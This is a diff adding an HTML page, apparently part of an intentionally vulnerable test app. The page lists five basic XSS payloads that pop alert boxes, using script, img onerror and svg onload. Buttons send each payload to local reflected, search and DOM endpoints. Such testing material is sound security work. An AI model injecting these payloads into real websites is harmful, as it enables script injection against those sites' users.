@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>XSS Test Payloads</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            max-width: 1000px;
+            margin: 50px auto;
+            padding: 20px;
+            background-color: #f5f5f5;
+        }
+        .warning {
+            background: #ff6b6b;
+            color: white;
+            padding: 20px;
+            border-radius: 5px;
+            margin-bottom: 30px;
+            text-align: center;
+        }
+        .payload {
+            background: white;
+            padding: 15px;
+            margin: 10px 0;
+            border-left: 4px solid #3498db;
+            border-radius: 3px;
+        }
+        code {
+            background: #ecf0f1;
+            padding: 2px 6px;
+            border-radius: 3px;
+            font-family: 'Courier New', monospace;
+        }
+        .test-button {
+            background: #3498db;
+            color: white;
+            padding: 8px 15px;
+            border: none;
+            border-radius: 3px;
+            cursor: pointer;
+            margin-left: 10px;
+        }
+        .test-button:hover {
+            background: #2980b9;
+        }
+        h1 {
+            color: #2c3e50;
+        }
+    </style>
+</head>
+<body>
+    <div class="warning">
+        <h2>⚠️ XSS Testing Interface</h2>
+        <p>This page provides quick links to test various XSS payloads</p>
+        <p><strong>For authorized testing purposes only!</strong></p>
+    </div>
+
+    <h1>Quick Test Payloads</h1>
+
+    <div class="payload">
+        <h3>Reflected XSS - Basic Alert</h3>
+        <code>&lt;script&gt;alert('XSS')&lt;/script&gt;</code>
+        <button class="test-button" onclick="testReflected('&lt;script&gt;alert(\'XSS\')&lt;/script&gt;')">Test</button>
+    </div>
+
+    <div class="payload">
+        <h3>Reflected XSS - Image Tag</h3>
+        <code>&lt;img src=x onerror=alert('XSS')&gt;</code>
+        <button class="test-button" onclick="testReflected('&lt;img src=x onerror=alert(\'XSS\')&gt;')">Test</button>
+    </div>
+
+    <div class="payload">
+        <h3>Reflected XSS - SVG</h3>
+        <code>&lt;svg onload=alert('XSS')&gt;</code>
+        <button class="test-button" onclick="testReflected('&lt;svg onload=alert(\'XSS\')&gt;')">Test</button>
+    </div>
+
+    <div class="payload">
+        <h3>Search XSS - GET Parameter</h3>
+        <code>?q=&lt;script&gt;alert('XSS')&lt;/script&gt;</code>
+        <button class="test-button" onclick="testSearch('&lt;script&gt;alert(\'XSS\')&lt;/script&gt;')">Test</button>
+    </div>
+
+    <div class="payload">
+        <h3>DOM XSS - Hash Fragment</h3>
+        <code>#&lt;img src=x onerror=alert('DOM-XSS')&gt;</code>
+        <button class="test-button" onclick="testDOM('#&lt;img src=x onerror=alert(\'DOM-XSS\')&gt;')">Test</button>
+    </div>
+
+    <script>
+        function testReflected(payload) {
+            window.location.href = '/reflected?input=' + encodeURIComponent(payload);
+        }
+
+        function testSearch(payload) {
+            window.location.href = '/search?q=' + encodeURIComponent(payload);
+        }
+
+        function testDOM(hash) {
+            window.location.href = '/dom' + hash;
+        }
+    </script>
+
+    <p style="margin-top: 40px;"><a href="/">← Back to Home</a></p>
+</body>
+</html>
